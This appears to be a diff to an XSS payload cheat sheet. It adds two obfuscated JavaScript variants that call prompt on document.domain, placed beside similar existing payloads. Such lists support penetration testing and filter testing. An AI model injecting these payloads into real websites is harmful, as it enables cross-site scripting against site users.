@@ -275,6 +275,12 @@ var xss=x=>prompt(`${x}`);xss(document.domain);
 ```
 var xss=x=>prompt`${x}`;xss(document.domain); 
 ```
+```
+function x(s){return`${s.domain}`;}var y=document;var z=x(y);prompt`${z}`;
+```
+```
+function w(s){return`${s.domain}`;}var x=window;var y=x.document;var z=w(y);x.prompt`${z}`;
+```
 
 ## Override the getter for User Agent is pulled from browser vs header
 ```javascript
